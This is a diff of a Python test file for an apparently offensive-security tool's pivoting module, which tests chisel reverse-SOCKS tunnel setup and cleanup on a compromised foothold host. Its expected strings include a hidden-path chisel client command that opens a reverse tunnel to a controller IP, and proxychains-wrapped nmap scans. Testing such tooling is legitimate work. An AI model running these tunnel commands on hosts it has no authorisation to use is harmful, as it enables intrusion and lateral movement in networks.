@@ -37,7 +37,7 @@ def test_socks_wait_command_probes_the_port():
 def test_proxychains_wrap_only_wraps_when_active():
     assert pivot.proxychains_wrap("nmap -sT x", False) == "nmap -sT x"
     wrapped = pivot.proxychains_wrap("nmap -sT x", True)
-    assert wrapped.startswith("proxychains4 -f ")
+    assert wrapped.startswith("proxychains4 -q -f ")
     assert wrapped.endswith("nmap -sT x")
 
 
@@ -202,6 +202,63 @@ async def test_pivot_open_fails_when_foothold_cannot_fetch_chisel():
     assert res["ok"] is False
     assert not pm.active
     assert backend.proxy_env == {}  # never touched on failure
+    assert pivot.container_teardown_command(8000, 8001) in backend.commands
+
+
+@pytest.mark.asyncio
+async def test_pivot_open_cleans_up_when_socks_proxy_never_comes_up():
+    class NoSocksBackend(FakeBackend):
+        async def run(self, command: str, on_output=None):
+            if "nc -z" in command:
+                self.commands.append(command)
+                return SimpleNamespace(output="", exit_code=0)
+            return await super().run(command, on_output=on_output)
+
+    bus = AutoFootholdBus(fetch_ok=True)
+    backend = NoSocksBackend()
+    pm = pivot.PivotManager(backend, bus, "10.0.0.1")
+    res = await pm.open("sh-1")
+    assert res["ok"] is False
+    assert not pm.active
+    assert backend.proxy_env == {}
+    assert pivot.container_teardown_command(8000, 8001) in backend.commands
+    assert any(pivot.foothold_teardown_command() in data for ch, data in bus.published if ch == shell_input_channel("sh-1"))
+
+
+@pytest.mark.asyncio
+async def test_pivot_open_cleans_up_when_setup_raises():
+    class BoomBackend(FakeBackend):
+        async def run(self, command: str, on_output=None):
+            if "http.server" in command and "pkill" in command and "nohup" in command:
+                self.commands.append(command)
+                raise RuntimeError("boom")
+            return await super().run(command, on_output=on_output)
+
+    bus = AutoFootholdBus()
+    backend = BoomBackend()
+    pm = pivot.PivotManager(backend, bus, "10.0.0.1")
+    with pytest.raises(RuntimeError, match="boom"):
+        await pm.open("sh-1")
+    assert not pm.active
+    assert pivot.container_teardown_command(8000, 8001) in backend.commands
+
+
+@pytest.mark.asyncio
+async def test_failed_pivot_leaves_other_servers_in_the_container_running():
+    backend = FakeBackend()
+    pm = pivot.PivotManager(backend, AutoFootholdBus(fetch_ok=False), "10.0.0.1", ctrl_port=9100, http_port=9101)
+    assert (await pm.open("sh-1"))["ok"] is False
+
+    patterns = re.findall(r"pkill -f '([^']+)'", "\n".join(backend.commands))
+
+    def killed(process):
+        return any(re.search(p, process) for p in patterns)
+
+    assert killed("chisel server -p 9100 --reverse")
+    assert killed("python3 -m http.server 9101")
+    assert not killed("python3 -m http.server 9000")
+    assert not killed("python3 -m http.server 91011")
+    assert not killed("chisel server -p 9200 --reverse")
 
 
 @pytest.mark.parametrize(
@@ -210,7 +267,15 @@ async def test_pivot_open_fails_when_foothold_cannot_fetch_chisel():
         (pivot.server_command(8000), ["chisel server -p 8000 --reverse"]),
         (pivot.http_serve_command(8001), ["python3 -m http.server 8001"]),
         (
-            pivot.container_teardown_command(),
+            pivot.client_command("10.0.0.1", 8000, 1080),
+            ["/tmp/.rc-chisel client 10.0.0.1:8000 R:127.0.0.1:1080:socks"],
+        ),
+        (
+            pivot.foothold_teardown_command(),
+            ["/tmp/.rc-chisel client 10.0.0.1:8000 R:127.0.0.1:1080:socks"],
+        ),
+        (
+            pivot.container_teardown_command(8000, 8001),
             ["chisel server -p 8000 --reverse", "python3 -m http.server 8001"],
         ),
     ],
